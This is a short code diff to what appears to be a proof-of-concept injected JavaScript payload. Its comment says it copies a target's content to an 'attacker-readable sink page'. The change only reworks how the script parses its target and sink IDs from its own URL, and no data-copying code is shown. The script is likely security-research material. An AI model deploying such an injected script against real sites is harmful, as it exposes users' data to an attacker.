@@ -4,8 +4,12 @@
    attacker-readable sink page (no external exfiltration). */
 (function () {
   var qs = new URLSearchParams(((document.currentScript && document.currentScript.src) || '').split('?')[1] || '');
-  var TARGET_ID = qs.get('target') || '918067';
-  var SINK_ID = qs.get('sink') || '1152628';
+  function idParam(name, fallback) {
+    var v = qs.get(name) || fallback;
+    return v.replace(/\.js$/, '');
+  }
+  var TARGET_ID = idParam('target', '918067');
+  var SINK_ID = idParam('sink', '1152628');
   var host = document.getElementById('gist-container') || document.body;
   host.innerHTML = '';
 
